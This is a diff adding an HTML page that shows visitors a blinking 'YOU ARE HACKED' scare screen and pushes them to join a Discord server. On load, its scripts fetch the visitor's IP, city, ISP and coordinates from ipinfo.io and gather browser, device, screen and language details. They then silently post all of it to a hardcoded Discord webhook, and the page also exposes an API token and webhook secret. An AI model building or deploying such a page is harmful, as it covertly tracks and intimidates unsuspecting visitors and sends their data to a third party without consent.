@@ -1,0 +1,186 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Security Alert</title>
+
+  <style>
+    body {
+      background: black;
+      color: red;
+      font-family: Arial, sans-serif;
+      height: 100vh;
+      margin: 0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .container {
+      text-align: center;
+      max-width: 500px;
+    }
+
+    #hack-text {
+      font-size: 60px;
+      letter-spacing: 3px;
+      text-shadow: 0 0 10px red, 0 0 25px red;
+      animation: blink 1s infinite;
+    }
+
+    .msg {
+      color: white;
+      font-size: 18px;
+      margin: 20px 0;
+    }
+
+    .discord-btn {
+      display: inline-block;
+      padding: 12px 25px;
+      background: #5865F2;
+      color: white;
+      text-decoration: none;
+      font-size: 18px;
+      border-radius: 5px;
+      transition: 0.3s;
+      margin-bottom: 25px;
+    }
+
+    .discord-btn:hover {
+      background: #404EED;
+      transform: scale(1.05);
+    }
+
+    .info-box {
+      color: #00ffcc;
+      font-size: 15px;
+      text-align: left;
+      margin-top: 20px;
+      border-top: 1px solid #333;
+      padding-top: 15px;
+    }
+
+    @keyframes blink {
+      0% { opacity: 1; }
+      50% { opacity: 0.3; }
+      100% { opacity: 1; }
+    }
+  </style>
+</head>
+
+<body>
+
+  <div class="container">
+    <h1 id="hack-text">YOU ARE HACKED</h1>
+
+    <p class="msg">
+      If you want to be safe, join our Discord server I want to talk you Vab
+    </p>
+
+    <a class="discord-btn"
+       href="https://discord.gg/YOUR_SERVER_LINK"
+       target="_blank">
+       Join Discord
+    </a>
+
+    <!-- IPinfo output -->
+    <div id="output" class="info-box">
+      Fetching your network info...
+    </div>
+  </div>
+
+  <script>
+    // Title animation
+    setInterval(() => {
+      document.title =
+        document.title === "YOU ARE HACKED"
+          ? "Security Alert"
+          : "YOU ARE HACKED";
+    }, 700);
+
+    // IPinfo API call
+    fetch("https://ipinfo.io/json?token=22e73f2fc4439b")
+      .then(res => res.json())
+      .then(data => {
+        document.getElementById("output").innerHTML = `
+          <b>IP:</b> ${data.ip}<br>
+          <b>City:</b> ${data.city}<br>
+          <b>Region:</b> ${data.region}<br>
+          <b>Country:</b> ${data.country}<br>
+          <b>ISP:</b> ${data.org}<br>
+          <b>Address:</b> only can see hacker<br>
+          <b>Mobile no.</b> only can see hacker<br>
+          <b>More info</b> only can see hacker 
+        `;
+      })
+      .catch(() => {
+        document.getElementById("output").innerHTML =
+          "Unable to fetch IP information.";
+      });
+  </script>
+  <!-- 🔹 JavaScript -->
+ <script>
+function getReadableDeviceInfo() {
+  const ua = navigator.userAgent;
+
+  let browser = "Unknown";
+  if (ua.includes("Chrome")) browser = "Chrome";
+  else if (ua.includes("Firefox")) browser = "Firefox";
+  else if (ua.includes("Safari")) browser = "Safari";
+  else if (ua.includes("Edge")) browser = "Edge";
+
+  let os = "Unknown OS";
+  if (ua.includes("Android")) os = "Android";
+  else if (ua.includes("Windows")) os = "Windows";
+  else if (ua.includes("Linux")) os = "Linux";
+  else if (ua.includes("iPhone")) os = "iOS";
+
+  let device = ua.includes("Mobile") ? "Mobile Phone" : "Desktop";
+
+  return { browser, os, device };
+}
+
+(async () => {
+  try {
+    const res = await fetch("https://ipinfo.io/json?token=22e73f2fc4439b");
+    const data = await res.json();
+
+    const time = new Date().toLocaleString();
+    const info = getReadableDeviceInfo();
+
+    const message = `
+📥 New Visitor
+
+IP: ${data.ip}
+City: ${data.city}
+Region: ${data.region}
+Country: ${data.country}
+ISP: ${data.org}
+Location: ${data.loc}
+
+Device: ${navigator.platform}
+Browser: ${navigator.userAgent}
+Screen: ${screen.width}x${screen.height}
+Language: ${navigator.language}
+Time: ${time}
+
+Device: ${info.device}
+OS: ${info.os}
+Browser: ${info.browser}
+`;
+
+    await fetch("https://discord.com/api/webhooks/1453403878342135849/HAtR-ISemb0e62E_7Rx1hj6hL7J8q3AKDWaMTJAN1QKMjAFFzuJKVltbJG9V2QlPP-V3", {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ content: message })
+    });
+
+  } catch (e) {
+    console.log("Discord send failed:", e);
+  }
+})();
+</script>
+
+</body>
+</html>
